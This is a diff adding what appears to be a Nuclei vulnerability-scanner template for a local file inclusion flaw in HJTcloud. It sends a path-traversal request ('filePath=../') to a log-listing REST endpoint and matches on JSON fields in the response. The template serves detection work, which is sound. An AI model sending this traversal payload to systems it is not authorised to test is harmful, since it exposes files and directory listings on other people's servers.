@@ -1,0 +1,30 @@
+id: hjtcloud-rest-arbitrary-file-read
+info:
+  name: HJTcloud - Local File Inclusion
+  severity: high
+  tags:
+  - hjtcloud
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/him/api/rest/V1.0/system/log/list?filePath=../'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"name":'
+    - '"length":'
+    - '"filePath":'
+    - '"list":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
